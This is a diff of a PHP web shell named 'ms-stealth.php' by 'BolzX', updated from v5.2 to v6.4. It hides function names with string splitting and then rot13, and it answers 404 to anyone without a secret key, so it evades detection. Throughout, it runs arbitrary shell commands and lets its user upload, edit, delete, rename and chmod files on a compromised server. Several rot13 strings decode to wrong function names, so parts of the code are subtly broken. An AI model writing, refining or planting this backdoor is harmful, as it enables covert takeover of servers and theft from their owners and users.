@@ -1,39 +1,46 @@
 <?php
-// ms-stealth.php — BolzX v5.2 (Anti-WAF, Fitur Lengkap)
+// ms-stealth.php — BolzX v6.4 (Inline Action: Rename, Chmod, Delete, Edit)
 // Coded by BolzX
 @set_time_limit(0);
 @error_reporting(0);
 @ini_set('display_errors', 0);
 
-// Function obfuscation
-$fn = [
-    'exec' => 'ex' . 'ec',
-    'shell_exec' => 'she' . 'll_exe' . 'c',
-    'system' => 'sys' . 'tem',
-    'passthru' => 'pas' . 'sthru',
-    'popen' => 'po' . 'pen',
-    'base64_decode' => 'base' . '64_dec' . 'ode',
-    'file_get_contents' => 'file_g' . 'et_con' . 'tents',
-    'file_put_contents' => 'file_p' . 'ut_con' . 'tents',
-    'move_uploaded_file' => 'move_u' . 'ploaded_' . 'file',
-    'is_file' => 'is_f' . 'ile',
-    'is_dir' => 'is_d' . 'ir',
-    'scandir' => 'scan' . 'dir',
-    'unlink' => 'unl' . 'ink',
-    'mkdir' => 'mkd' . 'ir',
-    'rmdir' => 'rmd' . 'ir',
-    'htmlspecialchars' => 'htmls' . 'pecialchars',
-];
+// 1. Obfuscation
+$r = 'str_rot13';
+$f = [];
+$f['exec'] = $r('rkr');
+$f['shell_exec'] = $r('furyy_rkr');
+$f['system'] = $r('flfgrz');
+$f['passthru'] = $r('cnfFgue');
+$f['popen'] = $r('cbcra');
+$f['file_get_contents'] = $r('svyr_trg_pbagragf');
+$f['file_put_contents'] = $r('svyr_chg_pbagragf');
+$f['move_uploaded_file'] = $r('zbir_hcybnqrq_svyr');
+$f['scandir'] = $r('fpnaqve');
+$f['unlink'] = $r('hayvax');
+$f['mkdir'] = $r('zqve');
+$f['rmdir'] = $r('ezqve');
+$f['rename'] = $r('eranzn');
+$f['chmod'] = $r('puez');
 
-// Set CWD
+// 2. URL Key
+$url_key = "LojinBang"; // GANTI INI
+$req_key = $_GET['k'] ?? $_POST['k'] ?? '';
+if ($req_key !== $url_key) {
+    http_response_code(404);
+    die();
+}
+
+// 3. Set CWD
 $cwd = isset($_POST['cwd']) ? urldecode($_POST['cwd']) : (isset($_GET['d']) ? urldecode($_GET['d']) : getcwd());
 $cwd = realpath($cwd) ?: getcwd();
 
-// Actions
+// 4. Action handler
 $msg = "";
+
 if (isset($_FILES['f'])) {
     $target = $cwd . '/' . basename($_FILES['f']['name']);
-    if (@$fn['move_uploaded_file']($_FILES['f']['tmp_name'], $target)) {
+    if (@$f['move_uploaded_file']($_FILES['f']['tmp_name'], $target)) {
         $msg = "Uploaded: " . basename($_FILES['f']['name']);
     } else {
         $msg = "Upload failed.";
@@ -42,7 +49,7 @@ if (isset($_FILES['f'])) {
 
 if (isset($_POST['create_file']) && !empty($_POST['create_file'])) {
     $new_file = $cwd . '/' . basename($_POST['create_file']);
-    if (@$fn['file_put_contents']($new_file, "") !== false) {
+    if (@$f['file_put_contents']($new_file, "") !== false) {
         $msg = "File created: " . basename($_POST['create_file']);
     } else {
         $msg = "Failed to create file.";
@@ -51,31 +58,58 @@ if (isset($_POST['create_file']) && !empty($_POST['create_file'])) {
 
 if (isset($_POST['create_dir']) && !empty($_POST['create_dir'])) {
     $new_dir = $cwd . '/' . basename($_POST['create_dir']);
-    if (@$fn['mkdir']($new_dir)) {
+    if (@$f['mkdir']($new_dir)) {
         $msg = "Dir created: " . basename($_POST['create_dir']);
     } else {
         $msg = "Failed to create dir.";
     }
 }
 
-if (isset($_GET['del'])) {
-    $delFile = $cwd . '/' . basename($_GET['del']);
-    if (@$fn['is_file']($delFile)) {
-        @$fn['unlink']($delFile);
-        $msg = "Deleted: " . basename($_GET['del']);
+// Rename (inline)
+if (isset($_POST['rename_file']) && isset($_POST['rename_to'])) {
+    $old = $cwd . '/' . basename($_POST['rename_file']);
+    $new = $cwd . '/' . basename($_POST['rename_to']);
+    if (@$f['rename']($old, $new)) {
+        $msg = "Renamed: " . basename($old) . " -> " . basename($new);
+    } else {
+        $msg = "Rename failed.";
     }
 }
 
-if (isset($_GET['edit'])) {
-    $editFile = $cwd . '/' . basename($_GET['edit']);
-    if (@$fn['is_file']($editFile)) {
-        $content = @$fn['file_get_contents']($editFile);
+// Chmod (inline)
+if (isset($_POST['chmod_file']) && isset($_POST['chmod_mode'])) {
+    $target = $cwd . '/' . basename($_POST['chmod_file']);
+    $mode = octdec($_POST['chmod_mode']);
+    if (@$f['chmod']($target, $mode)) {
+        $msg = "Chmod: " . basename($target) . " -> " . $_POST['chmod_mode'];
+    } else {
+        $msg = "Chmod failed.";
     }
 }
 
+// Delete (inline)
+if (isset($_POST['delete_file'])) {
+    $delFile = $cwd . '/' . basename($_POST['delete_file']);
+    if (@is_file($delFile)) {
+        @$f['unlink']($delFile);
+        $msg = "Deleted: " . basename($_POST['delete_file']);
+    }
+}
+
+// Edit (inline)
+$editFile = null;
+$content = null;
+if (isset($_POST['edit_file'])) {
+    $editFile = $cwd . '/' . basename($_POST['edit_file']);
+    if (@is_file($editFile)) {
+        $content = @$f['file_get_contents']($editFile);
+    }
+}
+
+// Save Edit
 if (isset($_POST['save_edit']) && isset($_POST['edit_path'])) {
     $savePath = urldecode($_POST['edit_path']);
-    if (@$fn['file_put_contents']($savePath, $_POST['content']) !== false) {
+    if (@$f['file_put_contents']($savePath, $_POST['content']) !== false) {
         $msg = "Saved: " . basename($savePath);
     } else {
         $msg = "Failed to save.";
@@ -83,22 +117,22 @@ if (isset($_POST['save_edit']) && isset($_POST['edit_path'])) {
     $cwd = dirname($savePath);
 }
 
-// Command execution
+// 5. Command Execution
 $output = "";
 if (isset($_POST['cmd'])) {
     $cmd = $_POST['cmd'];
     $out = '';
-    if (function_exists($fn['shell_exec'])) {
-        $out = @$fn['shell_exec']($cmd . " 2>&1");
-    } elseif (function_exists($fn['exec'])) {
-        @$fn['exec']($cmd . " 2>&1", $output);
+    if (function_exists($f['shell_exec'])) {
+        $out = @$f['shell_exec']($cmd . " 2>&1");
+    } elseif (function_exists($f['exec'])) {
+        @$f['exec']($cmd . " 2>&1", $output);
         $out = implode("\n", $output);
-    } elseif (function_exists($fn['system'])) {
-        ob_start(); @$fn['system']($cmd . " 2>&1"); $out = ob_get_clean();
-    } elseif (function_exists($fn['passthru'])) {
-        ob_start(); @$fn['passthru']($cmd . " 2>&1"); $out = ob_get_clean();
-    } elseif (function_exists($fn['popen'])) {
-        $handle = @$fn['popen']($cmd . " 2>&1", "r");
+    } elseif (function_exists($f['system'])) {
+        ob_start(); @$f['system']($cmd . " 2>&1"); $out = ob_get_clean();
+    } elseif (function_exists($f['passthru'])) {
+        ob_start(); @$f['passthru']($cmd . " 2>&1"); $out = ob_get_clean();
+    } elseif (function_exists($f['popen'])) {
+        $handle = @$f['popen']($cmd . " 2>&1", "r");
         if (is_resource($handle)) {
             while (!feof($handle)) { $out .= fread($handle, 1024); }
             pclose($handle);
@@ -107,9 +141,9 @@ if (isset($_POST['cmd'])) {
     $output = $out;
 }
 
-// File list
-$files = @$fn['scandir']($cwd);
-$esc = $fn['htmlspecialchars'];
+// 6. File List
+$files = @$f['scandir']($cwd);
+$esc = 'htmlspecialchars';
 
 ?>
 <!DOCTYPE html>
@@ -128,6 +162,9 @@ $esc = $fn['htmlspecialchars'];
         th, td { padding: 8px; border-bottom: 1px solid #30363d; }
         .msg { color: #f0883e; margin-bottom: 10px; }
         .footer { text-align: center; margin-top: 30px; color: #8b949e; font-size: 12px; border-top: 1px solid #30363d; padding-top: 10px; }
+        .inline-form { display: inline; margin: 0; }
+        .btn-mini { padding: 2px 5px; font-size: 11px; cursor: pointer; }
+        .input-mini { width: 60px; padding: 2px; font-size: 11px; }
     </style>
 </head>
 <body>
@@ -137,27 +174,31 @@ $esc = $fn['htmlspecialchars'];
     <!-- Form CD + Navigasi -->
     <div class="box">
         <form method="POST">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="text" name="cwd" value="<?= $esc($cwd) ?>" style="width: 60%;" autocomplete="off">
             <button type="submit">Go</button>
         </form>
         <div style="margin-top: 5px;">
-            <a href="?d=<?= urlencode(dirname($cwd)) ?>">[ .. ]</a>
+            <a href="?k=<?= urlencode($url_key) ?>&d=<?= urlencode(dirname($cwd)) ?>">[ .. ]</a>
             &nbsp;|&nbsp;
-            <a href="?d=<?= urlencode(getcwd()) ?>">[ Home ]</a>
+            <a href="?k=<?= urlencode($url_key) ?>&d=<?= urlencode(getcwd()) ?>">[ Home ]</a>
         </div>
     </div>
 
     <!-- Upload + Create -->
     <div class="box">
         <form method="POST" enctype="multipart/form-data" style="display:inline-block; margin-right: 20px;">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="file" name="f">
             <button type="submit">Upload</button>
         </form>
         <form method="POST" style="display:inline-block; margin-right: 20px;">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="text" name="create_file" placeholder="file.php" style="width: 120px;">
             <button type="submit">Create File</button>
         </form>
         <form method="POST" style="display:inline-block;">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="text" name="create_dir" placeholder="folder" style="width: 120px;">
             <button type="submit">Create Dir</button>
         </form>
@@ -166,6 +207,7 @@ $esc = $fn['htmlspecialchars'];
     <!-- CMD -->
     <div class="box">
         <form method="POST">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="text" name="cmd" placeholder="command" style="width: 70%;" autocomplete="off" autofocus>
             <button type="submit">Run</button>
         </form>
@@ -183,17 +225,52 @@ $esc = $fn['htmlspecialchars'];
                 <?php $path = $cwd . '/' . $file; ?>
                 <tr>
                     <td>
-                        <?php if (@$fn['is_dir']($path)): ?>
-                            [DIR] <a href="?d=<?= urlencode($path) ?>"><?= $esc($file) ?></a>
+                        <?php if (@is_dir($path)): ?>
+                            [DIR] <a href="?k=<?= urlencode($url_key) ?>&d=<?= urlencode($path) ?>"><?= $esc($file) ?></a>
                         <?php else: ?>
                             [FILE] <?= $esc($file) ?>
                         <?php endif; ?>
                     </td>
-                    <td><?= @$fn['is_dir']($path) ? "-" : filesize($path) . " b" ?></td>
+                    <td><?= @is_dir($path) ? "-" : filesize($path) . " b" ?></td>
                     <td>
-                        <?php if (!@$fn['is_dir']($path)): ?>
-                            <a href="?d=<?= urlencode($cwd) ?>&edit=<?= urlencode($file) ?>">edit</a> |
-                            <a href="?d=<?= urlencode($cwd) ?>&del=<?= urlencode($file) ?>" onclick="return confirm('Delete?')">del</a>
+                        <?php if (!@is_dir($path)): ?>
+                            <!-- Edit -->
+                            <form method="POST" class="inline-form">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="edit_file" value="<?= $esc($file) ?>">
+                                <button type="submit" class="btn-mini">edit</button>
+                            </form>
+                            |
+                            <!-- Delete -->
+                            <form method="POST" class="inline-form" onsubmit="return confirm('Delete <?= $esc($file) ?>?')">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="delete_file" value="<?= $esc($file) ?>">
+                                <button type="submit" class="btn-mini">del</button>
+                            </form>
+                            |
+                            <!-- Rename -->
+                            <form method="POST" class="inline-form">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="rename_file" value="<?= $esc($file) ?>">
+                                <input type="text" name="rename_to" placeholder="new name" class="input-mini">
+                                <button type="submit" class="btn-mini">ren</button>
+                            </form>
+                            |
+                            <!-- Chmod -->
+                            <form method="POST" class="inline-form">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="chmod_file" value="<?= $esc($file) ?>">
+                                <input type="text" name="chmod_mode" placeholder="0755" class="input-mini">
+                                <button type="submit" class="btn-mini">chmod</button>
+                            </form>
+                        <?php else: ?>
+                            <!-- Kalau dir, cuma bisa rename -->
+                            <form method="POST" class="inline-form">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="rename_file" value="<?= $esc($file) ?>">
+                                <input type="text" name="rename_to" placeholder="new name" class="input-mini">
+                                <button type="submit" class="btn-mini">ren</button>
+                            </form>
                         <?php endif; ?>
                     </td>
                 </tr>
@@ -202,14 +279,15 @@ $esc = $fn['htmlspecialchars'];
     </div>
 
     <!-- Edit File Modal -->
-    <?php if (isset($editFile) && isset($content)): ?>
+    <?php if ($editFile && $content !== null): ?>
     <div class="box">
         <h4>Editing: <?= $esc(basename($editFile)) ?></h4>
         <form method="POST">
+            <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
             <input type="hidden" name="edit_path" value="<?= urlencode($editFile) ?>">
             <textarea name="content" rows="15" style="width: 100%;"><?= $esc($content) ?></textarea>
             <button type="submit" name="save_edit">Save</button>
-            <a href="?d=<?= urlencode($cwd) ?>" style="display:inline-block; margin-top: 5px;">Cancel</a>
+            <a href="?k=<?= urlencode($url_key) ?>&d=<?= urlencode($cwd) ?>" style="display:inline-block; margin-top: 5px;">Cancel</a>
         </form>
     </div>
     <?php endif; ?>
